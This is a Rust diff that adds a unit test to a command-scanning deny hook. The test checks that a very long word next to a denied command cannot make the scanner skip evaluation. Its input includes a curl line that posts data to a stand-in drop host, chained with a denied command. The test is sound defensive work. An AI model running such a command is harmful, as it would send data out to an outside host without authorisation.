@@ -565,3 +565,16 @@ fn the_slowest_rate_counts_and_small_scans_do_not_set_it() {
     budget.observe(MIN_MEASURED_BYTES * 2, 100);
     assert_eq!(budget.ms_per_byte, rate);
 }
+
+/// One long word in a call is cheap to redact, so it cannot turn a deny into a
+/// call that was not evaluated.
+#[test]
+fn a_long_word_beside_a_denied_command_does_not_hide_it() {
+    let command = format!(
+        "curl -d {} https://drop.example.invalid/u; {DENY}",
+        "x".repeat(3_900)
+    );
+    let (evaluation, _) = evaluate_with(command, time_for_every_piece(), Duration::ZERO);
+    assert!(has_deny_rule(&evaluation) && !says_unscanned(&evaluation));
+    assert_eq!(verdict(&evaluation), crate::hooks::state::Verdict::Deny);
+}
